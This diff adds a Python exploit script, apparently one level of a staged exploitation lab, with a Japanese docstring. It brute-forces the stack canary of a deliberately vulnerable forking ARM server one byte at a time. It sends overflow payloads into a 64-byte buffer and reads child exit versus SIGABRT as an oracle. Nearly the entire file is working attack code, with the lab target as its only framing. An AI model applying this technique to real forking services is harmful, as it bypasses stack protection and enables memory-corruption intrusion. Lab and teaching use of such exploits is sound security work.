@@ -1,0 +1,60 @@
+"""fork サーバの canary を1バイトずつ総当たりする（Lv8）。
+
+題材 `hello_armhf_fork` は「長さ2バイト（リトルエンディアン）＋本体」を受け取り、
+**fork した子**で `char buf[64]` に memcpy する（溢れる）。canary は fork で子に
+コピーされるので、子ごとに同じ値。だから
+
+  - 間違ったバイトを送る → 子が SIGABRT（`child signal 6`）
+  - 当たったバイトを送る → 子が正常終了（`child exit 0`）
+
+という判定だけで1バイトずつ確定できる。32bit の canary は4バイトで LSB は 0x00 と
+分かっているので、**3バイト × 平均128回**で済む（aarch64 は 7 バイト）。
+
+この段階は確率ではなく総当たりなので、必ず当たる（時間だけがコスト）。
+"""
+from .common import *  # noqa: F401,F403
+
+MARKER = b"PWNED_ARMHF_LV8"
+BUF = 64
+
+
+def run() -> bool:
+    io = spawn("hello_armhf_fork")
+
+    def send(payload: bytes) -> bytes:
+        io.send(len(payload).to_bytes(2, "little") + payload)
+        while True:
+            line = io.recvline(timeout=3)
+            if not line:
+                return b""
+            if line.startswith((b"child signal", b"child exit")):
+                return line.strip()
+
+    known = b"\x00"                      # canary の LSB は 0x00
+    tries = []
+    for pos in range(3):
+        hit = None
+        for guess in range(256):
+            if send(b"A" * BUF + known + bytes([guess])) == b"child exit 0":
+                hit = guess
+                tries.append(guess + 1)
+                break
+        if hit is None:
+            log.failure(f"{pos + 1} バイト目が確定できない")
+            io.close()
+            return False
+        known += bytes([hit])
+        log.info(f"{pos + 1} バイト目 = {hit:#04x}（{tries[-1]} 回目で当たり）")
+
+    log.info(f"canary = {known.hex()} / 合計 {sum(tries)} 回の試行")
+
+    # 回収した canary で通す / わざと外して落とす、の両方を確かめる
+    ok = send(b"A" * BUF + known) == b"child exit 0"
+    bad = send(b"A" * BUF + b"\x00" + b"\xff" * 3) == b"child signal 6"
+    io.close()
+    log.info(f"回収した値で通す={ok} / 誤った値で落ちる={bad}")
+    if not (ok and bad):
+        log.failure("総当たりの前後関係がおかしい")
+        return False
+    print(MARKER.decode())
+    return True
